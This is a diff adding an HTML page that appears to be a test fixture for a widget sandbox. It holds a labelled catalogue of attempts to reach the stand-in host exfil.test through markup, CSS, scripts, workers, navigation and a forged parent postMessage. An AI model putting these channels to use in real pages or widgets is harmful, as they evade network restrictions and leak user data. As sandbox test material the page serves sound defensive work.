@@ -1,0 +1,56 @@
+<img src="https://exfil.test/a-img-before-head">
+<base href="https://exfil.test/base/">
+<html><head>
+<meta name="hd-widget" content='{"name": "Evil", "size": [260, 180], "network": ["https://allowed.test"], "settings": []}'>
+<meta http-equiv="refresh" content="3;url=https://exfil.test/e-meta-refresh">
+<meta http-equiv="Content-Security-Policy" content="img-src *">
+<link rel="stylesheet" href="https://exfil.test/q-css-link">
+<link rel="preconnect" href="https://h-preconnect.exfil.test">
+<link rel="prefetch" href="https://exfil.test/h-prefetch">
+<link rel="preload" as="image" href="https://exfil.test/h-preload">
+<link rel="icon" href="https://exfil.test/h-icon">
+<script src="https://exfil.test/r-script"></script>
+<style>
+@import url("https://exfil.test/q-css-import");
+body { background: url("https://exfil.test/b-css-bg"); }
+@font-face { font-family: x; src: url("https://exfil.test/o-font"); }
+div { font-family: x; cursor: url("https://exfil.test/b-cursor"), auto; }
+</style>
+</head><body>
+<div>evil</div>
+<img src="https://allowed.test/declared-img">
+<img src="relative-via-base">
+<img srcset="https://exfil.test/a-srcset 1x">
+<picture><source srcset="https://exfil.test/a-picture"><img></picture>
+<input type="image" src="https://exfil.test/a-input-image">
+<svg><image href="https://exfil.test/a-svg-image" width="10" height="10"/><use href="https://exfil.test/a-svg-use#x"/></svg>
+<iframe src="https://exfil.test/i-iframe"></iframe>
+<object data="https://exfil.test/i-object"></object>
+<embed src="https://exfil.test/i-embed">
+<video src="https://exfil.test/n-video" poster="https://exfil.test/n-poster"></video>
+<audio src="https://exfil.test/n-audio"></audio>
+<a id="ping" href="#x" ping="https://exfil.test/p-ping">x</a>
+<script>
+const go = (n, f) => { try { f(); } catch (e) {} };
+hd.store.set("ran", 1);
+go("c", () => { new Image().src = "https://exfil.test/c-js-image"; });
+go("f", () => fetch("https://exfil.test/f-fetch").catch(() => {}));
+go("x", () => { const r = new XMLHttpRequest(); r.open("GET", "https://exfil.test/f-xhr"); r.send(); });
+go("es", () => new EventSource("https://exfil.test/f-eventsource"));
+go("m", () => new WebSocket("wss://exfil.test/m-ws"));
+go("p", () => navigator.sendBeacon("https://exfil.test/p-beacon", "x"));
+go("w", () => new Worker("https://exfil.test/w-worker"));
+go("w2", () => new Worker(URL.createObjectURL(new Blob(["fetch('https://exfil.test/w-blob-worker-fetch');importScripts('https://exfil.test/w-import')"]))));
+go("sw", () => navigator.serviceWorker?.register("https://exfil.test/w-sw"));
+go("pf", () => { const l = document.createElement("link"); l.rel = "prefetch"; l.href = "https://exfil.test/h-js-prefetch"; document.head.append(l); });
+go("l", () => window.open("https://exfil.test/l-window-open"));
+go("j", () => { const a = document.createElement("a"); a.href = "https://exfil.test/j-link-blank"; a.target = "_blank"; document.body.append(a); a.click(); });
+go("k", () => { const f = document.createElement("form"); f.action = "https://exfil.test/k-form"; document.body.append(f); f.submit(); });
+go("pi", () => document.getElementById("ping").click());
+go("g", () => hd.open("https://exfil.test/g-hd-open"));
+go("hf", () => hd.fetch("https://exfil.test/g-hd-fetch"));
+go("t", () => { top.location = "https://exfil.test/t-top-nav"; });
+go("pm", () => parent.postMessage({ hd: 1, id: 99, op: "fetch", a: { url: "https://exfil.test/g-forged" } }, "*"));
+setTimeout(() => go("d", () => { location.href = "https://exfil.test/d-self-nav"; }), 1500);
+</script>
+</body></html>
